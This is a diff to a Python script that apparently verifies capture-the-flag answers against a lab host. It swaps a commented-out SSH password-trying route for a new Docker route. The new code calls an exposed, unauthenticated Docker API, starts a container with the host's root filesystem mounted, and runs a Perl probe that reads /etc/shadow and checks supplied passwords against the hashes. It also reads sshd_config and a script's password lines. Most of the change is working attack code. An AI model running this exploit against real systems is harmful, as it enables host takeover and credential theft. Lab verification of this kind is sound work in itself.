@@ -23,8 +23,8 @@ ROUTES_FOR = {
     "INF-06": ["qdrant"],
     "LLM-01": ["chat", "ollama"],
     "LLM-02": ["chat", "qdrant"],
-    "INF-08": ["ssh"],
-    "joker": ["ssh"],
+    "INF-08": ["docker"],
+    "joker": ["docker"],
 }
 DEFERRED = {
     "INF-01": "path traversal",
@@ -145,39 +145,83 @@ def route_chat(target, port, token, models=("assistant", "handbook")):
     return "\n".join(chunks)
 
 
-def route_ssh(target, config):
-    if not config or shutil.which("sshpass") is None:
+# def route_ssh(target, config):
+#     if not config or shutil.which("sshpass") is None:
+#         return None
+#     read_cmd = "cat /etc/ssh/sshd_config /opt/joker.sh 2>/dev/null"
+#     chunks = []
+#     got_files = False
+#     for idn in config.get("identities", []):
+#         user, pw = idn.get("userName"), idn.get("password")
+#         if not user or not pw:
+#             continue
+#         cmd = ["sshpass", "-p", pw, "ssh", "-o", "StrictHostKeyChecking=no",
+#                "-o", "ConnectTimeout=6", f"{user}@{target}",
+#                read_cmd if not got_files else "id"]
+#         try:
+#             r = subprocess.run(cmd, capture_output=True, text=True, timeout=30)
+#         except subprocess.TimeoutExpired:
+#             continue
+#         if r.returncode == 0:
+#             chunks.append(pw)  # a password that works is a flag
+#             if not got_files and r.stdout.strip():
+#                 chunks.append(r.stdout)
+#                 got_files = True
+#     return "\n".join(chunks) if chunks else None
+
+# This runs inside a container on the target and reads the sshd and joker flags from the
+# mounted host, and checks each known password against the shadow hash.
+DOCKER_PROBE = r'''
+system('grep -h PermitRootLogin /host/etc/ssh/sshd_config 2>/dev/null');
+system('grep -hE "PASS=|#flag:" /host/opt/joker.sh 2>/dev/null');
+open(my $f, "/host/etc/shadow") or exit;
+my %h; while (<$f>) { my @p = split /:/; $h{$p[0]} = $p[1]; }
+for my $k (keys %ENV) {
+    next unless $k =~ /^PW_(.+)/;
+    my ($u, $x) = ($1, $h{$1});
+    print "shadow $u " . (($x && crypt($ENV{$k}, $x) eq $x) ? "MATCH $ENV{$k}" : "no") . "\n";
+}
+'''
+
+
+def route_docker(target, port, config):
+    if not config:
         return None
-    read_cmd = "cat /etc/ssh/sshd_config /opt/joker.sh 2>/dev/null"
-    chunks = []
-    got_files = False
-    for idn in config.get("identities", []):
-        user, pw = idn.get("userName"), idn.get("password")
-        if not user or not pw:
-            continue
-        cmd = ["sshpass", "-p", pw, "ssh", "-o", "StrictHostKeyChecking=no",
-               "-o", "ConnectTimeout=6", f"{user}@{target}",
-               read_cmd if not got_files else "id"]
-        try:
-            r = subprocess.run(cmd, capture_output=True, text=True, timeout=30)
-        except subprocess.TimeoutExpired:
-            continue
-        if r.returncode == 0:
-            chunks.append(pw)  # a password that works is a flag
-            if not got_files and r.stdout.strip():
-                chunks.append(r.stdout)
-                got_files = True
-    return "\n".join(chunks) if chunks else None
+    base = f"http://{target}:{port}"
+    st, info = http("GET", f"{base}/version")
+    if st != 200 or not isinstance(info, dict):
+        return None
+    st, images = http("GET", f"{base}/images/json")
+    tags = [t for im in images for t in (im.get("RepoTags") or [])] if isinstance(images, list) else []
+    image = next((t for t in tags if "ollama" in t), tags[0] if tags else None)
+    if not image:
+        return None
+    env = [f"PW_{i['userName']}={i['password']}" for i in config.get("identities", [])
+           if i.get("userName") and i.get("password")]
+    body = {"Image": image, "Entrypoint": ["perl", "-e", DOCKER_PROBE], "Env": env,
+            "Tty": True, "HostConfig": {"Binds": ["/:/host:ro"]}}
+    st, out = http("POST", f"{base}/containers/create", body)
+    cid = out.get("Id") if isinstance(out, dict) else None
+    if not cid:
+        return None
+    try:
+        http("POST", f"{base}/containers/{cid}/start")
+        http("POST", f"{base}/containers/{cid}/wait", timeout=180)
+        st, logs = http("GET", f"{base}/containers/{cid}/logs?stdout=true&stderr=true")
+    finally:
+        http("DELETE", f"{base}/containers/{cid}?force=true&v=true")
+    return logs if isinstance(logs, str) else None
 
 
 def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--manifest", required=True)
     ap.add_argument("--target", required=True)
-    ap.add_argument("--config", help="configuration.json, for the host checks (needs sshpass)")
+    ap.add_argument("--config", help="configuration.json, for the host checks via the docker socket")
     ap.add_argument("--ollama-port", type=int, default=11434)
     ap.add_argument("--webui-port", type=int, default=80)
     ap.add_argument("--qdrant-port", type=int, default=6333)
+    ap.add_argument("--docker-port", type=int, default=2375)
     args = ap.parse_args()
 
     manifest = json.load(open(args.manifest, encoding="utf-8"))
@@ -200,7 +244,7 @@ def main():
     if admin_email and inf04:
         evidence["webui_admin"] = route_webui_admin(args.target, args.webui_port, admin_email, inf04)
     evidence["chat"] = route_chat(args.target, args.webui_port, token)
-    evidence["ssh"] = route_ssh(args.target, config)
+    evidence["docker"] = route_docker(args.target, args.docker_port, config)
 
     available = [name for name, text in evidence.items() if text]
     print(f"routes reached: {', '.join(available) or 'none'}")
@@ -212,8 +256,8 @@ def main():
         if entry in DEFERRED:
             rows.append((entry, flag, "skip", DEFERRED[entry]))
             continue
-        if entry in HOST_ENTRIES and not evidence["ssh"]:
-            rows.append((entry, flag, "skip", "host check, run with --config on Kali"))
+        if entry in HOST_ENTRIES and not evidence.get("docker"):
+            rows.append((entry, flag, "skip", "host check, run with --config"))
             continue
         routes = ROUTES_FOR.get(entry, [])
         hits = [name for name in routes if evidence.get(name) and flag in evidence[name]]
